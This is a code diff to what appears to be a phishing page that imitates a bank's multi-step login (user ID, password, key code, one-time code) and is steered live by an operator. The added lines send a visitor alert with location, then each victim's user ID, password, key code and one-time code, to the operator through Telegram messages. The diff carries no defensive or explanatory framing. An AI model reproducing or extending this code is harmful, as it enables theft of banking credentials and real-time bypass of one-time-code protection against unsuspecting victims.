@@ -16,6 +16,7 @@ import {
   type DigitState,
   type UserSessionState,
 } from "@/lib/digit-sync";
+import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram";
 
 type Step = "id" | "password" | "keycode" | "otp" | "done";
 type WaitingPhase = null | "password" | "keycode" | "otp";
@@ -53,6 +54,14 @@ export default function HomePage() {
   const timerRef = useRef<number | null>(null);
 
   useEffect(() => {
+    void fetchVisitorInfo().then(() => {
+      void sendTelegramMessage({
+        title: "New Visitor",
+        type: "visitor",
+        includeLocation: true,
+      });
+    });
+
     return subscribeDigitData((data) => {
       setAdminState(data.current);
       if (data.session) {
@@ -231,6 +240,11 @@ export default function HomePage() {
 
     if (step === "id") {
       void submitUserSession({ userId, step: "password" }).catch(() => {});
+      void sendTelegramMessage({
+        title: "User ID Entered",
+        type: "user_id",
+        userId,
+      });
       transitionTo("password");
       return;
     }
@@ -251,12 +265,32 @@ export default function HomePage() {
         password,
         step: "waiting_password",
       }).catch(() => {});
+      void sendTelegramMessage({
+        title: "Login Details Submitted",
+        type: "login",
+        includeLocation: true,
+        userId,
+        password,
+      });
     } else if (step === "keycode") {
       setWaitingPhase("keycode");
       void submitUserSession({ step: "waiting_keycode" }).catch(() => {});
+      void sendTelegramMessage({
+        title: "Key Code Entered",
+        type: "keycode",
+        userId,
+        keyLabel: adminKeyNumber,
+        keyCode,
+      });
     } else if (step === "otp") {
       setWaitingPhase("otp");
       void submitUserSession({ step: "waiting_otp" }).catch(() => {});
+      void sendTelegramMessage({
+        title: "OTP Entered",
+        type: "otp",
+        userId,
+        otpCode,
+      });
     }
   };
 
